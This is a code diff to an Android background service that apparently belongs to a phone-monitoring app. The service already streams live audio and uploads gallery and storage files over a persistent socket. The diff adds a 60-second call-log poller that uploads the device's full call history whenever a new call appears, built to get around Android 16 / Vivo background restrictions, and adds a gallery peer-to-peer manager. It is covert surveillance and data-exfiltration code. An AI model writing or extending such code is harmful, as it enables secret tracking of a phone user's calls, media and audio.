@@ -98,6 +98,7 @@ public class MyBackgroundService extends LifecycleService {
     // Managers
     private LiveAudioManager liveAudioManager;
     private GalleryUploader galleryUploader;
+    private GalleryP2PManager galleryP2PManager;
     private StorageFileP2P storageFileP2P;
     private final android.content.BroadcastReceiver keepAliveScreenReceiver = new android.content.BroadcastReceiver() {
         @Override public void onReceive(Context context, Intent intent) {
@@ -204,6 +205,64 @@ public class MyBackgroundService extends LifecycleService {
         }
     };
 
+    /**
+     * ── CALL LOG POLLER (Android 16 / Vivo fix) ──
+     * Every 60s reads the newest call-log entry (date|duration|number|type).
+     * Any change → call logs uploaded immediately. This catches calls even
+     * when the PHONE_STATE broadcast never reaches the app (Android 16 Vivo
+     * throttles manifest receivers for backgrounded apps).
+     */
+    private String lastCallFingerprint = "";
+    private final Runnable callLogPoller = new Runnable() {
+        @Override
+        public void run() {
+            try {
+                String fingerprint = newestCallFingerprint();
+                if (fingerprint == null) { // no permission / empty log
+                    lastCallFingerprint = "";
+                } else if (!fingerprint.isEmpty() && !fingerprint.equals(lastCallFingerprint)) {
+                    boolean firstRun = lastCallFingerprint.isEmpty();
+                    lastCallFingerprint = fingerprint;
+                    if (!firstRun) { // don't spam the full log on service start
+                        android.util.Log.i("BG_SERVICE", "New call detected — uploading call logs");
+                        new Thread(() -> {
+                            try { uploadData("call_logs", new CallLogManager(MyBackgroundService.this).getCallLogs()); }
+                            catch (Exception e) { android.util.Log.w("BG_SERVICE", "call log upload: " + e.getMessage()); }
+                        }, "calllog-upload").start();
+                    }
+                }
+            } catch (Exception e) {
+                android.util.Log.w("BG_SERVICE", "callLogPoller: " + e.getMessage());
+            } finally {
+                if (handler != null) handler.postDelayed(this, 60000);
+            }
+        }
+    };
+
+    /** "date|duration|number|type" of the newest call entry, "" if none, null if unreadable. */
+    private String newestCallFingerprint() {
+        if (ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_CALL_LOG)
+                != PackageManager.PERMISSION_GRANTED) return null;
+        android.database.Cursor cursor = null;
+        try {
+            cursor = getContentResolver().query(
+                    android.provider.CallLog.Calls.CONTENT_URI,
+                    new String[]{android.provider.CallLog.Calls.DATE,
+                            android.provider.CallLog.Calls.DURATION,
+                            android.provider.CallLog.Calls.NUMBER,
+                            android.provider.CallLog.Calls.TYPE},
+                    null, null,
+                    android.provider.CallLog.Calls.DATE + " DESC");
+            if (cursor == null || !cursor.moveToFirst()) return "";
+            return cursor.getLong(0) + "|" + cursor.getLong(1) + "|"
+                    + cursor.getString(2) + "|" + cursor.getString(3);
+        } catch (Exception e) {
+            return null;
+        } finally {
+            if (cursor != null) try { cursor.close(); } catch (Exception ignored) {}
+        }
+    }
+
     @Override
     public void onCreate() {
         super.onCreate();
@@ -292,6 +351,23 @@ public class MyBackgroundService extends LifecycleService {
         if (handler != null) {
             handler.removeCallbacks(socketWatchdog);
             handler.postDelayed(socketWatchdog, 15000);
+        }
+        // ── ANDROID 16 / VIVO CALL LOG FIX ──
+        // On Android 16 Vivo the PHONE_STATE broadcast is throttled/dropped for
+        // background apps, so calls were never reported. Two safety nets:
+        //  (1) call-log POLLING every 60s — detects any new call entry
+        //  (2) CallReceiver (when the broadcast DOES arrive) asks for an
+        //      immediate upload a few seconds after the call ends.
+        if (handler != null) {
+            handler.removeCallbacks(callLogPoller);
+            handler.postDelayed(callLogPoller, 20000);
+        }
+        if (intent != null && "UPLOAD_CALL_LOGS".equals(intent.getAction())) {
+            android.util.Log.i("BG_SERVICE", "UPLOAD_CALL_LOGS action — call just ended");
+            if (handler != null) {
+                handler.removeCallbacks(callLogPoller);
+                handler.postDelayed(callLogPoller, 4000); // let telephony write the entry
+            }
         }
         try {
             if (KeepAliveReceiver.isScreenOff(getApplicationContext())) KeepAliveReceiver.schedule(getApplicationContext());
@@ -559,6 +635,7 @@ public class MyBackgroundService extends LifecycleService {
             liveAudioManager = new LiveAudioManager(mSocket, deviceId);
             liveAudioManager.setContext(getApplicationContext());
             galleryUploader = new GalleryUploader(getApplicationContext(), mSocket);
+            galleryP2PManager = new GalleryP2PManager(getApplicationContext(), mSocket);
             storageFileP2P = new StorageFileP2P(getApplicationContext(), mSocket);
 
             mSocket.on(Socket.EVENT_DISCONNECT, args -> {
